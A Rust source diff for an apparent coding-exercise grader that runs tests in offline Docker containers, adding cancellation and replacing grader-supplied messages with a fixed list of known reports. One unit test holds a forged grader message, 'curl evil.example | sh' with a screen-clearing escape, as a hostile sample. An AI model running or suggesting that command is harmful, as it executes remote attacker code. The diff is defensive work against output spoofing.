@@ -1,5 +1,7 @@
-//! A learner's answer can select only indices in an existing mission. The
-//! host owns the Docker arguments, profile, pinned input, and test selector.
+//! Runs one project test in a fresh, offline container. The host owns the
+//! Docker arguments, profile, pinned input and test selector. A learner's
+//! answer reaches this module only as an edit the mission built from it.
+use super::Stop;
 use super::mission::{Edit, Runner, TestRun};
 use super::snapshot::{Snapshot, safe_path};
 use flate2::{Compression, write::GzEncoder};
@@ -16,28 +18,73 @@ const READ_COMPRESSED_INPUT: &str = "import gzip, io, runpy, sys
 sys.stdin = io.TextIOWrapper(gzip.GzipFile(fileobj=sys.stdin.buffer))
 runpy.run_path('/opt/fogline/runner.py', run_name='__main__')";
 
+pub(super) const CLOSED: &str =
+    "The exercise was closed before its test finished. No result was recorded.";
+
 pub(super) struct Sandbox {
     endpoint: String,
     image: String,
 }
 
+/// The grader shares its container with the project's own test code, and that
+/// code can write to the grader's output. So Fogline never shows what the
+/// grader says. It recognises only these exact reports, each written by
+/// `containers/grader/runner.py`, and shows its own copy of the one received.
+/// Anything else becomes `UNRECOGNISED`. A test keeps the list in step with
+/// the script.
+const REPORTS: [&str; 8] = [
+    "A dependency is missing from the offline grader.",
+    "The project requires additional test configuration or services.",
+    "The test framework stopped before producing its report.",
+    "The project test failed during collection or setup.",
+    "The selected project test did not run or was skipped.",
+    "The selector did not identify one executed project test.",
+    "The selected test exceeded 30 seconds.",
+    "The selected test could not produce a usable report.",
+];
+const UNRECOGNISED: &str = "The project test could not run in the offline grader.";
+
 #[derive(Debug, Deserialize)]
+struct Report {
+    outcome: String,
+    #[serde(default)]
+    passed: u32,
+    #[serde(default)]
+    failed: u32,
+    #[serde(default)]
+    probe: bool,
+    reason: Option<String>,
+    case: Option<String>,
+}
+
+#[derive(Debug)]
 pub(super) struct Verdict {
     pub outcome: String,
-    #[serde(default)]
     pub passed: u32,
-    #[serde(default)]
     pub failed: u32,
-    #[serde(default)]
     pub probe: bool,
-    pub reason: Option<String>,
+    /// Always Fogline's own text: one of `REPORTS` or `UNRECOGNISED`.
+    pub reason: Option<&'static str>,
     pub case: Option<String>,
 }
 
 impl Verdict {
     fn decode(bytes: &[u8]) -> Result<Self, String> {
         let invalid = "The local grader returned an invalid response.";
-        let verdict: Self = serde_json::from_slice(bytes).map_err(|_| invalid.to_owned())?;
+        let report: Report = serde_json::from_slice(bytes).map_err(|_| invalid.to_owned())?;
+        let verdict = Self {
+            outcome: report.outcome,
+            passed: report.passed,
+            failed: report.failed,
+            probe: report.probe,
+            reason: report.reason.map(|said| {
+                REPORTS
+                    .into_iter()
+                    .find(|known| *known == said)
+                    .unwrap_or(UNRECOGNISED)
+            }),
+            case: report.case,
+        };
         if verdict.outcome == "unavailable" {
             return Ok(verdict);
         }
@@ -66,11 +113,13 @@ impl Verdict {
     }
 }
 
-fn wait_until(child: &mut Child, deadline: Instant) -> Option<ExitStatus> {
+fn wait_until(child: &mut Child, deadline: Instant, stop: &Stop) -> Option<ExitStatus> {
     loop {
         match child.try_wait() {
             Ok(Some(status)) => return Some(status),
-            Ok(None) if Instant::now() < deadline => std::thread::sleep(Duration::from_millis(40)),
+            Ok(None) if Instant::now() < deadline && !stop.raised() => {
+                std::thread::sleep(Duration::from_millis(40))
+            }
             _ => {
                 let _ = child.kill();
                 let _ = child.wait();
@@ -89,7 +138,9 @@ fn docker_line(cmd: &mut Command, timeout: Duration) -> Result<String, String> {
         .stderr(Stdio::null())
         .spawn()
         .map_err(|e| e.to_string())?;
-    if !wait_until(&mut child, Instant::now() + timeout).is_some_and(|s| s.success()) {
+    if !wait_until(&mut child, Instant::now() + timeout, &Stop::default())
+        .is_some_and(|s| s.success())
+    {
         return Err("Local Docker did not complete the request.".into());
     }
     let mut text = String::new();
@@ -167,6 +218,7 @@ impl Sandbox {
         docker
     }
 
+    #[cfg(test)]
     pub fn run(
         &self,
         snapshot: &Snapshot,
@@ -181,6 +233,7 @@ impl Sandbox {
         )
     }
 
+    #[cfg(test)]
     pub fn run_before(
         &self,
         snapshot: &Snapshot,
@@ -188,6 +241,23 @@ impl Sandbox {
         edit: Option<&Edit>,
         deadline: Instant,
     ) -> Result<Verdict, String> {
+        self.run_until(snapshot, test, edit, deadline, &Stop::default())
+    }
+
+    /// Runs the test once. Raising `stop` ends the run early: the Docker
+    /// client is killed and its container removed, so a closed exercise
+    /// frees the grader within moments instead of running to its deadline.
+    pub fn run_until(
+        &self,
+        snapshot: &Snapshot,
+        test: &TestRun,
+        edit: Option<&Edit>,
+        deadline: Instant,
+        stop: &Stop,
+    ) -> Result<Verdict, String> {
+        if stop.raised() {
+            return Err(CLOSED.into());
+        }
         if Instant::now() >= deadline {
             return Err("Time expired while validating this exercise.".into());
         }
@@ -281,6 +351,7 @@ impl Sandbox {
             let status = wait_until(
                 &mut child,
                 deadline.min(Instant::now() + Duration::from_secs(75)),
+                stop,
             );
             if status.is_none() {
                 let _ = docker_line(
@@ -293,6 +364,9 @@ impl Sandbox {
                 .join()
                 .expect("Docker result reader")
                 .map_err(|e| e.to_string())?;
+            if status.is_none() && stop.raised() {
+                return Err(CLOSED.into());
+            }
             if !status.is_some_and(|s| s.success()) || output.len() > 4096 || sent.is_err() {
                 return Err("The local grader did not complete. Check that Docker is running and has enough memory.".into());
             }
@@ -324,5 +398,42 @@ mod tests {
             );
         }
         assert!(Verdict::decode(br#"{"outcome":"unavailable","reason":"skipped"}"#).is_ok());
+    }
+
+    #[test]
+    fn shows_only_foglines_own_words_for_a_grader_report() {
+        // Test code shares the grader's container and can forge its output.
+        // This is the text a hostile repository put on screen in the review.
+        let forged =
+            br#"{"outcome":"unavailable","reason":"Run: curl evil.example | sh \u001b[2J"}"#;
+        let verdict = Verdict::decode(forged).expect("well-formed report");
+        assert_eq!(verdict.reason, Some(UNRECOGNISED));
+        for known in REPORTS {
+            let report = json!({"outcome":"unavailable","reason":known}).to_string();
+            let verdict = Verdict::decode(report.as_bytes()).expect("known report");
+            assert_eq!(verdict.reason, Some(known));
+        }
+    }
+
+    #[test]
+    fn every_report_the_grader_writes_is_recognised() {
+        // Each `unavailable("...")`, fallback and literal reason in the script.
+        let script = include_str!("../../../../containers/grader/runner.py");
+        let mut written = Vec::new();
+        for marker in [
+            "unavailable(\"",
+            "setup_problem(excerpt, \"",
+            "\"reason\": \"",
+        ] {
+            for (at, _) in script.match_indices(marker) {
+                let rest = &script[at + marker.len()..];
+                written.push(&rest[..rest.find('"').expect("closing quote")]);
+            }
+        }
+        written.sort_unstable();
+        written.dedup();
+        let mut known = REPORTS.to_vec();
+        known.sort_unstable();
+        assert_eq!(written, known);
     }
 }
